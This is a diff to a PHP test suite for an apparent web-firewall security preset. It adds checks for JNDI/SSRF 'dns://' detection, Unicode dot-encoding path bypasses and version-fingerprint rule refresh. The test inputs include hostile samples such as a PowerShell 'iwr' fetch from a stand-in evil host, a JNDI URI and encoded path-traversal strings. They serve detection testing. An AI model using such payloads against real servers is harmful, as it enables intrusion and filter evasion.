@@ -490,6 +490,10 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, 'powershell -nop -c iwr http://evil/a') === 1
 		&& preg_match($exploitRe, 'pwsh -Command Write-Host 1') === 1
 		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖 dns:// JNDI/SSRF 协议',
+		is_string($exploit)
+		&& preg_match($exploitRe, 'dns://evil.example/a') === 1
+		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
 		&& strpos($api->challengeHtml(), 'cbk_defender_') !== false);
@@ -598,6 +602,11 @@ if (class_exists('SecpresetAPI')) {
 		$ccPathRe !== ''
 		&& preg_match($ccPathRe, '/index.php%2e.css') === 1
 		&& preg_match($ccPathRe, '/index.phtml%2ebak') === 1
+		&& preg_match($ccPathRe, '/static/app.css') === 0);
+	preset_check('防 CC PATH_INFO 补丁覆盖 Unicode 点号编码',
+		$ccPathRe !== ''
+		&& preg_match($ccPathRe, '/index%u002ephp/app.css') === 1
+		&& preg_match($ccPathRe, '/index%uff0ephp/app.css') === 1
 		&& preg_match($ccPathRe, '/static/app.css') === 0);
 
 	$sqlChain = isset($chains['secpreset_sql_v1']) ? $chains['secpreset_sql_v1'] : null;
@@ -1265,7 +1274,12 @@ if (class_exists('SecpresetAPI')) {
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
-		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v18']));
+		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v1']));
+	$fpMeta = method_exists($api, 'rulesMetaName') ? strval($api->rulesMetaName()) : '';
+	preset_check('预设版本号固定为 V1 且写入规则内容指纹',
+		$fpMeta !== '' && strpos($fpMeta, 'secpreset_rules_') === 0
+		&& isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v1'])
+		&& isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta'][$fpMeta]));
 
 	$syncCalls = 0;
 	foreach ($GLOBALS['pf_apicalls'] as $a) {
@@ -1541,7 +1555,7 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$GLOBALS['pf_port'] = '';
 	$up1 = $api->applyToVhost('siteup', 'strict');
-	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v18']);
+	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v1']);
 	$GLOBALS['pf_state']['siteup|response']['chains']['BEGIN']['secpreset_resp_hardening_v1']['models'] = array(
 		'mark_remove_header#server' => array('attr' => 'Server', 'val' => '.*'),
 	);
@@ -1572,7 +1586,7 @@ if (class_exists('SecpresetAPI')) {
 		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $upEdits, true)
 		&& isset($upHard['mark_remove_header#aspnet'], $upHard['mark_remove_header#generator'])
 		&& strpos($upPath, '%2e%2e') !== false
-		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v18'])
+		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v1'])
 		&& $upSync === 1);
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
@@ -1587,6 +1601,39 @@ if (class_exists('SecpresetAPI')) {
 		is_array($up3) && !empty($up3['ok']) && empty($up3['changed'])
 		&& count(array_keys($up3['features'], 'skipped', true)) === 17
 		&& $upWrites === 0 && count($GLOBALS['pf_apicalls']) === 0);
+
+	/* 版本号固定 V1：规则代码变化仅指纹链缺失时也应刷新既有链 */
+	$GLOBALS['pf_state'] = array();
+	$GLOBALS['pf_calls'] = array();
+	$GLOBALS['pf_apicalls'] = array();
+	$GLOBALS['pf_port'] = '';
+	$fpName = method_exists($api, 'rulesMetaName') ? strval($api->rulesMetaName()) : '';
+	$fp1 = $api->applyToVhost('sitefp', 'strict');
+	$fp2 = null;
+	$fpEdits = array();
+	$fpPath = '';
+	if ($fpName !== '') {
+		unset($GLOBALS['pf_state']['sitefp']['chains']['!sec_preset_meta'][$fpName]);
+		$GLOBALS['pf_state']['sitefp']['chains']['!sec_preset_deny']['secpreset_path_guard_v1']['models']['acl_reg_path']['path'] = 'old';
+		$GLOBALS['pf_calls'] = array();
+		$GLOBALS['pf_apicalls'] = array();
+		$fp2 = $api->applyToVhost('sitefp', 'strict');
+		foreach ($GLOBALS['pf_calls'] as $call) {
+			if ($call['method'] === 'editChain') {
+				$fpEdits[] = $call['args'][0] . ':' . (isset($call['args'][1]['name']) ? $call['args'][1]['name'] : '');
+			}
+		}
+		$fpPath = isset($GLOBALS['pf_state']['sitefp']['chains']['!sec_preset_deny']['secpreset_path_guard_v1']['models']['acl_reg_path']['path'])
+			? $GLOBALS['pf_state']['sitefp']['chains']['!sec_preset_deny']['secpreset_path_guard_v1']['models']['acl_reg_path']['path'] : '';
+	}
+	preset_check('固定版本 V1 下规则指纹缺失自动 editChain 刷新',
+		is_array($fp1) && !empty($fp1['ok'])
+		&& is_array($fp2) && !empty($fp2['ok']) && !empty($fp2['changed'])
+		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $fpEdits, true)
+		&& strpos($fpPath, '%2e%2e') !== false
+		&& $fpName !== ''
+		&& isset($GLOBALS['pf_state']['sitefp']['chains']['!sec_preset_meta'][$fpName])
+		&& isset($GLOBALS['pf_state']['sitefp']['chains']['!sec_preset_meta']['secpreset_version_v1']));
 }
 
 /* ── 后台/模板/建站/宿主脚本接线 ── */
